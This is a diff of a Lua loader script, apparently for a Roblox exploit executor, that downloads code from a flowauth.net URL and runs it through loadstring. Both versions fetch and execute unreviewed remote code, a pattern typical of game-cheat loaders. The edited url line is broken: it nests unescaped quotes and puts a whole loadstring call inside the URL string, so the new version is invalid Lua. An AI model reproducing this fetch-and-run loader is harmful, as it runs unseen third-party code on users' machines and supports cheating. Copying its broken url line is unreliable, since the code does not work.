@@ -1,5 +1,25 @@
-local url = "https://flowauth.net/v1/loaders/420e57cc79bb7dcaa613a7e0b9cba7d1.lua"
+local url = "loadstring(game:HttpGet("https://flowauth.net/v1/loaders/420e57cc79bb7dcaa613a7e0b9cba7d1.lua"))()"
+
 local req = request or http_request or (syn and syn.request)
-local code = req and pcall(req, {Url = url, Method = "GET"}) and req({Url = url, Method = "GET"}).Body or game:HttpGet(url)
-local fn = loadstring(code)
-if fn then pcall(fn) end
+local code
+
+if req then
+    local ok, res = pcall(req, { Url = url, Method = "GET" })
+    if ok and type(res) == "table" then
+        code = res.Body
+    end
+end
+
+if not code then
+    local ok, body = pcall(function() return game:HttpGet(url) end)
+    if ok and type(body) == "string" then
+        code = body
+    end
+end
+
+if code then
+    local fn = loadstring(code)
+    if fn then
+        pcall(fn)
+    end
+end
